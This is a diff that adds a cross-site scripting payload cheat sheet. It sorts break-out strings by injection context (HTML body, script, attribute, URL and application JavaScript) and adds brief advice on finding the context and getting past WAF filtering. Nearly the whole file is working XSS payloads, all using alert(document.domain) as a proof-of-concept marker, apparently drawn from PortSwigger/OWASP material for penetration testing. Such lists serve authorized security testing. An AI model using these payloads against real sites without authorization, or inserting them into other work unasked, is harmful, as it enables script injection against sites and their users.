@@ -1,0 +1,32 @@
+# Break-out payloads BY CONTEXT. First find where the canary lands (open DOM / script / attribute /
+# URL / application-JS), then use the matching breakout. Context is the #1 factor. Source: arson XSS
+# methodology + PortSwigger/OWASP cheat sheets (pull element-specific payloads filtered by what the WAF allows).
+
+## 1) OPEN DOM (HTML body) — best case, create an element freely
+<script>alert(document.domain)</script>
+<img src=x onerror=alert(document.domain)>
+<svg onload=alert(document.domain)>
+<a href=javascript:alert(document.domain)>click</a>
+
+## 2) INSIDE <script> / JS context (reflected into a config value / JSON) — break the quotes, run JS
+';alert(document.domain)//
+";alert(document.domain)//
+</script><script>alert(document.domain)</script>
+`;alert(document.domain)//
+
+## 3) HTML ATTRIBUTE context — you MUST get a raw " to render, else you cannot break out
+"><script>alert(document.domain)</script>
+" autofocus onfocus=alert(document.domain) x="
+" onmouseover="alert(document.domain)
+# if inside a single-quoted attribute:
+' autofocus onfocus=alert(document.domain) x='
+# if you truly cannot emit a raw quote -> not breakable in this context (find an encoder-break first)
+
+## 4) URL context (href/src value) — javascript: / data: when a raw quote isn't available
+javascript:alert(document.domain)
+data:text/html,<script>alert(document.domain)</script>
+
+## 5) APPLICATION-JS code injection (reflected inside a .js response, near eval) — inject CODE not an element
+# cleanly terminate the existing statement, run yours, comment out the rest:
+;alert(document.domain);//
+")|alert(document.domain)|("
